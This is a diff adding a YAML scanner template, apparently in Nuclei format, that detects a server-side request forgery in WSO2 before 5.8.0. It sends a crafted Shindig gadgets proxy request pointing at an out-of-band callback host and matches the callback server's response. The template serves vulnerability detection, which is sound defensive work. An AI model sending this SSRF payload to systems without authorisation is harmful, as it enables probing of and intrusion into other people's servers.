@@ -1,0 +1,26 @@
+id: WSO2-2019-0598
+info:
+  name: WSO2 <5.8.0 - Server Side Request Forgery
+  severity: medium
+  tags:
+  - ssrf
+  - wso2
+  - shindig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/shindig/gadgets/proxy?container=default&url=http://oast.pro'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - Interactsh Server
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wso2
